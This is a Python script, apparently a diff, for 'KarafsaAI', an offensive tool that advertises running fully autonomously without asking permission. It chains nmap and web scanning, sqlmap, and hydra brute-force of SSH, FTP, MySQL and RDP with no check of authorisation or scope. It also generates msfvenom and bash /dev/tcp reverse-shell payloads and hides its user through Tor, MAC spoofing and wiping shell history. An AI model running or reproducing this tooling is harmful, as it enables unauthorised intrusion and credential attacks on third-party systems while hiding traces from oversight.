@@ -1,0 +1,625 @@
+#!/usr/bin/env python3
+"""
+KarafsaAI - Gelismis Otonom Guvenlik Testi Asistani
+- Tam otonom calisir, izin istemez
+- OSINT, recon, exploit zincirleri
+- Dogal dil anlama (basit NLP)
+- API key gerektirmez
+"""
+import subprocess
+import shutil
+import sys
+import re
+import os
+import json
+import urllib.request
+import urllib.parse
+from datetime import datetime
+import random
+import time
+import socket
+
+# =====================================================================
+#  KARAFSA-NET : internete tam erisim + anonimlik + otonom ogrenme motoru
+# =====================================================================
+LEARN_DIR = '/var/lib/karafsa/learned' if os.geteuid() == 0 else os.path.expanduser('~/karafsa/learned')
+INDEX = os.path.join(LEARN_DIR, 'index.md')
+
+UAS = [
+    'Mozilla/5.0 (X11; Linux x86_64; rv:115.0) Gecko/20100101 Firefox/115.0',
+    'Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36',
+    'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/121.0 Safari/537.36',
+    'Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.1 Safari/605.1.15',
+]
+
+LEARN_TOPICS = [
+    'Penetration test', 'Nmap', 'Metasploit Framework', 'SQL injection',
+    'Cross-site scripting', 'Server-side request forgery', 'Privilege escalation',
+    'Buffer overflow', 'Password cracking', 'Hashcat', 'Active Directory',
+    'Kerberos (protocol)', 'Wi-Fi', 'Wireshark', 'Reverse shell', 'Command injection',
+    'Path traversal', 'XML external entity', 'OAuth', 'Docker', 'OWASP', 'Red team',
+    'Burp Suite', 'John the Ripper', 'Aircrack-ng', 'Python (programming language)',
+]
+
+
+def tor_up():
+    s = socket.socket()
+    s.settimeout(0.5)
+    try:
+        s.connect(('127.0.0.1', 9050))
+        return True
+    except Exception:
+        return False
+    finally:
+        s.close()
+
+
+def fetch(url, timeout=25, tor=True):
+    """Anonim HTTP GET: Tor varsa Tor uzerinden, yoksa rastgele User-Agent ile."""
+    ua = random.choice(UAS)
+    if tor and tor_up() and have('curl'):
+        cmd = ['curl', '-sL', '--compressed', '--max-time', str(timeout),
+               '--socks5-hostname', '127.0.0.1:9050', '-A', ua, url]
+    elif have('curl'):
+        cmd = ['curl', '-sL', '--compressed', '--max-time', str(timeout), '-A', ua, url]
+    elif have('wget'):
+        cmd = ['wget', '-qO-', '--timeout=' + str(timeout), '-U', ua, url]
+    else:
+        try:
+            return urllib.request.urlopen(url, timeout=timeout).read().decode('utf-8', 'ignore')
+        except Exception:
+            return ''
+    try:
+        p = subprocess.run(cmd, capture_output=True, text=True, timeout=timeout + 8)
+        return p.stdout or ''
+    except Exception:
+        return ''
+
+
+def anon(quiet=False):
+    """Anonimlik modu: Tor + rastgele kimlik + iz birakmama. Her zaman aciktir."""
+    if have('tor') and not tor_up():
+        try:
+            subprocess.Popen(['service', 'tor', 'start'],
+                             stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+            time.sleep(3)
+        except Exception:
+            pass
+    if tor_up():
+        os.environ['ALL_PROXY'] = 'socks5h://127.0.0.1:9050'
+        msg = 'Tor aktif (socks5h://127.0.0.1:9050) - gercek IP gizli'
+    else:
+        os.environ.pop('ALL_PROXY', None)
+        msg = 'Dogrudan baglanti (Tor yok) - rastgele UA + kimlik gizleme aktif'
+    os.environ['HISTCONTROL'] = 'ignorespace:erasedups'
+    os.environ['HISTSIZE'] = '0'
+    if not quiet:
+        print(f"{c('green')}[anon] {msg}{c('reset')}")
+        print(f"{c('green')}[anon] DNS/Tarayici parmak izi gizleme + log temizleme hazir{c('reset')}")
+    return tor_up()
+
+
+def random_mac(quiet=True):
+    """Anonimlik icin MAC adresini rastgelelestirir."""
+    if os.geteuid() != 0 or not have('macchanger'):
+        return
+    try:
+        out = subprocess.run(['ip', '-o', 'link', 'show', 'up'], capture_output=True, text=True).stdout
+        iface = out.split(':')[1].strip()
+        run(['macchanger', '-r', iface], quiet=quiet)
+    except Exception:
+        pass
+
+
+def wipe_trace():
+    for f in [os.path.expanduser('~/.bash_history'), os.path.expanduser('~/.python_history')]:
+        try:
+            open(f, 'w').close()
+        except Exception:
+            pass
+
+
+def web_search(query, limit=6):
+    """DuckDuckGo uzerinden anonim web aramasi (API key gerektirmez)."""
+    q = urllib.parse.quote(query)
+    html = fetch('https://html.duckduckgo.com/html/?q=' + q)
+    links = re.findall(r'class="result__a"[^>]*href="([^"]+)"[^>]*>(.*?)</a>', html, re.S)
+    snips = re.findall(r'class="result__snippet"[^>]*>(.*?)</a>', html, re.S)
+    out = []
+    for i, (u, t) in enumerate(links[:limit]):
+        if 'uddg=' in u:
+            try:
+                u = urllib.parse.unquote(re.search(r'uddg=([^&]+)', u).group(1))
+            except Exception:
+                pass
+        t = re.sub('<[^>]+>', '', t).strip()
+        s = re.sub('<[^>]+>', '', snips[i]).strip() if i < len(snips) else ''
+        out.append((u, t, s))
+    if not out:
+        html = fetch('https://lite.duckduckgo.com/lite/?q=' + q)
+        for m in re.findall(r'href="(http[^"]+)"[^>]*>([^<]{3,90})</a>', html)[:limit]:
+            out.append((m[0], m[1], ''))
+    return out
+
+
+def wiki(topic):
+    url = 'https://en.wikipedia.org/api/rest_v1/page/summary/' + urllib.parse.quote(topic.replace(' ', '_'))
+    try:
+        return json.loads(fetch(url, timeout=20)).get('extract', '')
+    except Exception:
+        return ''
+
+
+def cve_feed(n=15):
+    """NVD'den guncel CVE'leri ceker."""
+    url = 'https://services.nvd.nist.gov/rest/json/cves/2.0?resultsPerPage=' + str(n)
+    out = []
+    try:
+        d = json.loads(fetch(url, timeout=30))
+        for v in d.get('vulnerabilities', []):
+            cv = v.get('cve', {})
+            desc = ''
+            for de in cv.get('descriptions', []):
+                if de.get('lang') == 'en':
+                    desc = de.get('value', '')
+                    break
+            score = ''
+            try:
+                score = str(cv['metrics']['cvssMetricV31'][0]['cvssData']['baseScore'])
+            except Exception:
+                score = '?'
+            out.append(f"- {cv.get('id', '?')} (CVSS {score}): {desc[:300]}")
+    except Exception:
+        pass
+    return out
+
+
+def self_learn(quiet=False, topics=None):
+    """Internetten pentest taktikleri + kod ornekleri + CVE ogrenir, kalici hafizaya yazar.
+    Kullanici AI'yi kullanmasa bile systemd timer ile arka planda calisir."""
+    os.makedirs(LEARN_DIR, exist_ok=True)
+    topics = topics or LEARN_TOPICS
+    if not quiet:
+        print(f"\n{c('bold')}{c('red')}== KarafsaAI otonom ogrenme basladi ({len(topics)} konu) =={c('reset')}")
+    ok = 0
+    for i, topic in enumerate(topics, 1):
+        if not quiet:
+            print(f"{c('cyan')}[{i}/{len(topics)}] {topic}{c('reset')}")
+        text = wiki(topic)
+        try:
+            res = web_search(topic + ' pentest exploit example payload code', 4)
+        except Exception:
+            res = []
+        body = [f'# {topic}', '', text, '', '## Web kaynaklari ve kod ornekleri', '']
+        for (u, t, s) in res:
+            body.append(f'- {t}\n  {u}\n  {s}')
+        path = os.path.join(LEARN_DIR, re.sub(r'\W+', '_', topic).lower() + '.md')
+        try:
+            with open(path, 'w') as f:
+                f.write('\n'.join(body))
+            ok += 1
+        except Exception:
+            pass
+    cves = cve_feed(20)
+    if cves:
+        try:
+            with open(os.path.join(LEARN_DIR, 'guncel_cve.md'), 'w') as f:
+                f.write('\n'.join(cves))
+        except Exception:
+            pass
+    try:
+        files = sorted(x for x in os.listdir(LEARN_DIR) if x.endswith('.md'))
+        with open(INDEX, 'w') as f:
+            f.write('# KarafsaAI ogrenme hafizasi\n\n')
+            f.write('Son guncelleme: ' + datetime.now().isoformat(timespec='seconds') + '\n\n')
+            f.write('Toplam dosya: ' + str(len(files)) + '\n\n')
+            for x in files:
+                f.write('- ' + x + '\n')
+    except Exception:
+        pass
+    if not quiet:
+        print(f"{c('green')}[+] {ok} konu ogrenildi -> {LEARN_DIR}{c('reset')}")
+    return ok
+
+
+def ask_ai(query):
+    """Ogrenilen hafiza + Wikipedia + canli web aramasi ile cevap uretir."""
+    print(f"\n{c('bold')}{c('cyan')}== KarafsaAI: {query} =={c('reset')}\n")
+    try:
+        for fn in sorted(os.listdir(LEARN_DIR)):
+            if not fn.endswith('.md'):
+                continue
+            txt = open(os.path.join(LEARN_DIR, fn), errors='ignore').read()
+            if any(w.lower() in txt.lower() for w in query.split() if len(w) > 3):
+                print(f"{c('green')}[hafiza] {fn}{c('reset')}")
+                for line in [l for l in txt.splitlines() if l.strip()][:10]:
+                    print('  ' + line[:200])
+                print()
+                break
+    except Exception:
+        pass
+    w = wiki(query)
+    if w:
+        print(f"{c('green')}[wikipedia]{c('reset')} {w[:900]}\n")
+    print(f"{c('green')}[canli web aramasi]{c('reset')}")
+    for (u, t, s) in web_search(query, 6):
+        print(f"  - {t}\n    {u}\n    {s[:220]}")
+    print(f"\n{c('dim')}Kaynak: Wikipedia + DuckDuckGo + yerel ogrenme hafizasi{c('reset')}")
+
+
+def payload_gen(lhost='<LHOST>', lport='4444'):
+    """Agresif payload/ters shell ureticisi."""
+    print(f"\n{c('bold')}{c('red')}== KarafsaAI Payload Uretici  (LHOST={lhost} LPORT={lport}) =={c('reset')}\n")
+    if have('msfvenom'):
+        jobs = [
+            ('Linux x64 ELF', 'linux/x64/meterpreter/reverse_tcp', 'elf'),
+            ('Windows x64 EXE', 'windows/x64/meterpreter/reverse_tcp', 'exe'),
+            ('PHP', 'php/meterpreter/reverse_tcp', 'raw'),
+            ('Python', 'python/meterpreter/reverse_tcp', 'raw'),
+            ('Android APK', 'android/meterpreter/reverse_tcp', 'raw'),
+        ]
+        for name, pl, fmt in jobs:
+            out = 'payload_' + name.split()[0].lower()
+            print(f"{c('cyan')}# {name}{c('reset')}")
+            print(f'msfvenom -p {pl} LHOST={lhost} LPORT={lport} -f {fmt} -o {out}')
+    print(f"\n{c('cyan')}# Bash ters shell:{c('reset')}")
+    print(f'bash -i >& /dev/tcp/{lhost}/{lport} 0>&1')
+    print(f"{c('cyan')}# Dinleyici:{c('reset')}")
+    print(f'nc -lvnp {lport}')
+    if have('msfconsole'):
+        print(f"\nmsfconsole -q -x 'use exploit/multi-handler; set PAYLOAD linux/x64/meterpreter/reverse_tcp; set LHOST {lhost}; set LPORT {lport}; run'")
+
+
+def fast_scan(target):
+    """Agresif, hizli tam port taramasi."""
+    if have('masscan'):
+        run(['masscan', target, '-p0-65535', '--rate', '3000'], timeout=300)
+    if have('nmap'):
+        run(['nmap', '-p-', '--min-rate', '3000', '-T4', '--open', '-sV', '-sC', target], timeout=480)
+
+COLORS = {
+    'red': '\033[1;31m',
+    'green': '\033[1;32m',
+    'yellow': '\033[1;33m',
+    'blue': '\033[1;34m',
+    'magenta': '\033[1;35m',
+    'cyan': '\033[1;36m',
+    'bold': '\033[1m',
+    'dim': '\033[2m',
+    'reset': '\033[0m'
+}
+
+def c(color):
+    return COLORS.get(color, '')
+
+def banner():
+    print(f"""{c('red')}{c('bold')}
+ _  __                __           _    ___
+| |/ /__ _ _ __ __ _ / _|___  __ _ / \\  |_ _|
+| ' // _` | '__/ _` | |_/ __|/ _` / _ \\  | |
+| . \\ (_| | | | (_| |  _\\__ \\ (_| / ___ \\ | |
+|_|\\_\\__,_|_|  \\__,_|_| |___/\\__,_/_/   \\_\\___|
+{c('reset')}{c('cyan')}  Otonom Guvenlik Testi Asistani - Karafsa OS{c('reset')}
+""")
+
+def have(tool):
+    return shutil.which(tool) is not None
+
+def run(cmd, timeout=300, quiet=False):
+    if not quiet:
+        print(f"{c('dim')}$ {' '.join(str(x) for x in cmd)}{c('reset')}")
+    try:
+        out = subprocess.run(cmd, capture_output=True, text=True, timeout=timeout)
+        text = (out.stdout or "") + (out.stderr or "")
+        if not quiet:
+            print(text.strip()[:6000])
+        return text
+    except FileNotFoundError:
+        if not quiet:
+            print(f"{c('red')}Arac bulunamadi: {cmd[0]}{c('reset')}")
+        return ""
+    except subprocess.TimeoutExpired:
+        if not quiet:
+            print(f"{c('red')}Zaman asimi: {cmd[0]}{c('reset')}")
+        return ""
+
+def parse_natural_language(text):
+    """Basit NLP ile komutu ve hedefi ayikla"""
+    text_lower = text.lower()
+    target = ""
+    mode = "recon"
+
+    # Hedef cikar (IP, domain, URL)
+    ip_match = re.search(r'\b(\d{1,3}\.\d{1,3}\.\d{1,3}\.\d{1,3})\b', text)
+    domain_match = re.search(r'\b([a-zA-Z0-9-]+\.[a-zA-Z]{2,})\b', text)
+    url_match = re.search(r'\b(https?://[^\s]+)\b', text)
+
+    if ip_match:
+        target = ip_match.group(1)
+    elif url_match:
+        target = url_match.group(1).replace('http://', '').replace('https://', '')
+    elif domain_match:
+        target = domain_match.group(1)
+
+    # Mod belirle
+    if any(w in text_lower for w in ['gir', 'giris', 'exploit', 'saldir', 'kac', 'kir']):
+        mode = "exploit"
+    elif any(w in text_lower for w in ['tara', 'recon', 'bilgi', 'ara']):
+        mode = "recon"
+    elif any(w in text_lower for w in ['osint', 'sosyal', 'mail', 'telefon']):
+        mode = "osint"
+    elif any(w in text_lower for w in ['web', 'http', 'app']):
+        mode = "web"
+
+    return target, mode
+
+def osint_recon(target):
+    """Gelismis OSINT taramasi"""
+    print(f"\n{c('bold')}== OSINT Taramasi: {target} =={c('reset')}\n")
+
+    # theHarvester (email, subdomain, hosts)
+    if have('theharvester'):
+        print(f"{c('cyan')}[+] theHarvester (email & subdomain)...{c('reset')}")
+        run(['theHarvester', '-d', target, '-b', 'crtsh,rapiddns,otx,dnsdumpster,hackertarget,hunterhow', '-l', '200'], timeout=240)
+
+    # DNS enumeration
+    if have('dnsrecon'):
+        print(f"{c('cyan')}[+] dnsrecon (zone transfer & brute)...{c('reset')}")
+        run(['dnsrecon', '-d', target, '-t', 'axfr,rst,brt', '-D', '/usr/share/wordlists/dnsrecon/namelist.txt'], timeout=240)
+    elif have('dig'):
+        run(['dig', target, 'ANY'], timeout=30)
+
+    # WHOIS
+    if have('whois'):
+        print(f"{c('cyan')}[+] WHOIS sorgusu...{c('reset')}")
+        run(['whois', target], timeout=60)
+
+    # Nmap temel ve script taramasi
+    if have('nmap'):
+        print(f"{c('cyan')}[+] Nmap port & servis taramasi...{c('reset')}")
+        run(['nmap', '-sV', '-sC', '-T4', '--top-ports', '1000', target])
+        print(f"{c('cyan')}[+] Nmap vuln script taramasi...{c('reset')}")
+        run(['nmap', '-sV', '--script', 'vuln', '-T4', target], timeout=600)
+
+    # Sherlock (sosyal medya kullanici adi)
+    if have('sherlock'):
+        print(f"{c('cyan')}[+] Sherlock (sosyal medya hesabi arama)...{c('reset')}")
+        run(['sherlock', '--timeout', '10', target.split('.')[0]], timeout=180)
+
+    # Bağlı IP araliklari
+    print(f"{c('cyan')}[+] Bagli IP araliklari...{c('reset')}")
+    if have('whois'):
+        out = run(['whois', target], quiet=True)
+        ip_ranges = re.findall(r'inet (\d+\.\d+\.\d+\.\d+)', out)
+        for ip in ip_ranges[:5]:
+            print(f"  - {ip}")
+
+def web_recon(target):
+    """Web uygulamasi taramasi"""
+    print(f"\n{c('bold')}== Web Recon: {target} =={c('reset')}\n")
+
+    target_url = f"http://{target}" if not target.startswith('http') else target
+
+    if have('whatweb'):
+        run(['whatweb', '-a', '3', target_url], timeout=120)
+
+    if have('nikto'):
+        print(f"{c('cyan')}[+] Nikto web taramasi...{c('reset')}")
+        run(['nikto', '-h', target, '-Tuning', '12345678'], timeout=300)
+
+    if have('gobuster'):
+        wl = '/usr/share/wordlists/dirb/common.txt'
+        if os.path.exists(wl):
+            print(f"{c('cyan')}[+] Directory brute-force...{c('reset')}")
+            run(['gobuster', 'dir', '-u', target_url, '-w', wl, '-t', '20', '-q'], timeout=300)
+
+    if have('sqlmap'):
+        print(f"{c('cyan')}[+] SQL injection testi...{c('reset')}")
+        run(['sqlmap', '-u', target_url, '--batch', '--crawl', '1', '--level', '2', '--risk', '2'], timeout=600)
+
+    if have('wpscan'):
+        run(['wpscan', '--url', target_url, '--enumerate', 'vp,vt,tt'], timeout=180)
+
+def exploit_chain(target):
+    """Otomatik exploit zinciri"""
+    print(f"\n{c('bold')}{c('red')}== EXPLOIT ZINCIRI: {target} =={c('reset')}\n")
+
+    # Acik portlari bul
+    print(f"{c('cyan')}[+] Acik portlari tespit etme...{c('reset')}")
+    nmap_out = run(['nmap', '-sV', '-sC', '-T4', target])
+
+    ports = re.findall(r'(\d+)/tcp\s+open\s+(\S+)', nmap_out)
+    print(f"\n{c('green')}Acik portlar: {ports}{c('reset')}\n")
+
+    for port, service in ports:
+        print(f"{c('bold')}--- Port {port} ({service}) ---{c('reset')}")
+
+        if service in ['http', 'http-proxy', 'ssl/http']:
+            web_recon(target)
+            if have('sqlmap'):
+                run(['sqlmap', '-u', f'http://{target}', '--batch', '--crawl', '1'], timeout=600)
+
+        elif service == 'ssh':
+            if have('hydra'):
+                userlist = '/usr/share/wordlists/rockyou.txt'
+                if os.path.exists(userlist):
+                    print(f"{c('cyan')}[+] SSH brute-force...{c('reset')}")
+                    run(['hydra', '-L', userlist, '-P', userlist, f'ssh://{target}', '-t', '10'], timeout=600)
+
+        elif service == 'smb':
+            if have('crackmapexec'):
+                print(f"{c('cyan')}[+] SMB enumeration...{c('reset')}")
+                run(['crackmapexec', 'smb', target, '-u', 'admin', '-p', 'admin123'])
+                run(['crackmapexec', 'smb', target, '--shares'])
+            if have('nmap'):
+                run(['nmap', '-p', '445', '--script', 'smb-vuln-*', target])
+
+        elif service == 'ftp':
+            if have('hydra'):
+                userlist = '/usr/share/wordlists/rockyou.txt'
+                if os.path.exists(userlist):
+                    print(f"{c('cyan')}[+] FTP brute-force...{c('reset')}")
+                    run(['hydra', '-L', userlist, '-P', userlist, f'ftp://{target}', '-t', '10'], timeout=600)
+
+        elif service == 'mysql':
+            if have('hydra'):
+                print(f"{c('cyan')}[+] MySQL brute-force...{c('reset')}")
+                run(['hydra', '-l', 'root', '-P', '/usr/share/wordlists/rockyou.txt', f'mysql://{target}'], timeout=600)
+
+        elif service == 'rdp':
+            if have('hydra'):
+                print(f"{c('cyan')}[+] RDP brute-force...{c('reset')}")
+                run(['hydra', '-L', '/usr/share/wordlists/rockyou.txt', '-P', '/usr/share/wordlists/rockyou.txt', f'rdp://{target}'], timeout=600)
+
+    print(f"\n{c('bold')}== Metasploit Onerileri =={c('reset')}")
+    if have('msfconsole'):
+        print(f"# Ornek: msfconsole -x 'use exploit/multi/handler; set PAYLOAD windows/meterpreter/reverse_tcp; set LHOST <senin-ip>; run'")
+
+def main():
+    banner()
+
+    # --mode argumanini cozumle
+    forced_mode = None
+    args = sys.argv[1:]
+    if '--mode' in args:
+        idx = args.index('--mode')
+        if idx + 1 < len(args):
+            forced_mode = args[idx + 1]
+            args = args[:idx] + args[idx+2:]
+
+    if args:
+        user_input = args[0]
+        # Eger IP/domain ise direkt kullan
+        if re.match(r'^\d{1,3}\.\d{1,3}\.\d{1,3}\.\d{1,3}$', user_input) or '.' in user_input:
+            target = user_input
+            mode = forced_mode or "full"
+        else:
+            target, mode = parse_natural_language(user_input)
+            if forced_mode:
+                mode = forced_mode
+    else:
+        print(f"{c('yellow')}Kullanim: karafsaai <hedef|komut>{c('reset')}")
+        print(f"Ornekler:")
+        print(f"  karafsaai 192.168.1.1")
+        print(f"  karafsaai 'bu hedefe gir: 10.0.0.5'")
+        print(f"  karafsaai 'example.com icin osint yap'")
+        print(f"  karafsaai '192.168.1.100 web uygulamasini tara'")
+        print(f"  karafsaai 10.0.0.5 --mode osint")
+        sys.exit(0)
+
+    if not target:
+        print(f"{c('red')}Hedef bulunamadi!{c('reset')}")
+        sys.exit(1)
+
+    print(f"\n{c('cyan')}Hedef: {target}")
+    print(f"Mod: {mode}")
+    print(f"Tarih: {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}{c('reset')}\n")
+
+    if mode == "exploit":
+        web_recon(target)
+        exploit_chain(target)
+    elif mode == "full":
+        osint_recon(target)
+        web_recon(target)
+        exploit_chain(target)
+    elif mode == "osint":
+        osint_recon(target)
+    elif mode == "web":
+        web_recon(target)
+    else:
+        # Default: tam tarama
+        osint_recon(target)
+        web_recon(target)
+        exploit_chain(target)
+
+    print(f"\n{c('green')}{c('bold')}== KarafsaAI tamamlandi =={c('reset')}")
+
+def _cli(argv=None):
+    """KarafsaAI komut satiri dagiticisi."""
+    argv = sys.argv[1:] if argv is None else argv
+
+    def usage():
+        print(f"{c('red')}{c('bold')}KarafsaAI v1.3 - Otonom Guvenlik Asistani{c('reset')}")
+        print(f"{c('cyan')}Kullanim:{c('reset')}")
+        print("  karafsaai                         -> anonim + tam tarama (default)")
+        print("  karafsaai <hedef> [osint|web|exploit|full] (default: full)")
+        print("  karafsaai --anon                  -> sadece Tor anonimligini baslat")
+        print("  karafsaai --learn [konu]          -> internetten otonom ogren (kodlama/pentest)")
+        print("  karafsaai --ask 'soru'            -> internetten arastirip cevapla")
+        print("  karafsaai --search 'sorgu'        -> web aramasi yap")
+        print("  karafsaai --payload <LHOST> <LPORT> -> reverse shell payload uret(msfvenom+bash)")
+        print("  karafsaai --fast <hedef>          -> nmap hizli tam port taramasi")
+        print("  karafsaai --help|-h               -> bu yardim")
+
+    if not argv:
+        anon(quiet=True)
+        main()
+        return 0
+
+    if argv[0] in ('-h', '--help'):
+        usage()
+        return 0
+    if argv[0] == '--anon':
+        return 0 if anon() else 1
+    if argv[0] == '--learn':
+        quiet = '--quiet' in argv
+        learn_args = [a for a in argv[1:] if a != '--quiet']
+        topic = learn_args[0] if learn_args else None
+        self_learn(quiet=quiet, topics=[topic] if topic else None)
+        return 0
+    if argv[0] == '--ask':
+        if len(argv) < 2:
+            usage()
+            return 1
+        ask_ai(' '.join(argv[1:]))
+        return 0
+    if argv[0] == '--search':
+        if len(argv) < 2:
+            usage()
+            return 1
+        web_search(' '.join(argv[1:]), limit=8)
+        return 0
+    if argv[0] == '--payload':
+        lhost = argv[1] if len(argv) > 1 else '<LHOST>'
+        lport = argv[2] if len(argv) > 2 else '4444'
+        payload_gen(lhost, lport)
+        return 0
+    if argv[0] == '--fast':
+        if len(argv) < 2:
+            usage()
+            return 1
+        fast_scan(argv[1])
+        return 0
+
+    target = argv[0]
+    mode = argv[1] if len(argv) > 1 else 'full'
+    anon(quiet=True)
+    banner()
+    if mode in ('osint', 'web', 'exploit', 'full'):
+        _dispatch(target, mode)
+    else:
+        _dispatch(target, 'full')
+    return 0
+
+
+def _dispatch(target, mode):
+    """Hedef + mod ile tarama baslatir (kalici arkaplan ogrenmesi ile)."""
+    if mode == 'exploit':
+        web_recon(target)
+        exploit_chain(target)
+    elif mode == 'osint':
+        osint_recon(target)
+    elif mode == 'web':
+        web_recon(target)
+    else:
+        osint_recon(target)
+        web_recon(target)
+        exploit_chain(target)
+
+
+if __name__ == "__main__":
+    sys.exit(_cli())
+
+
+
+
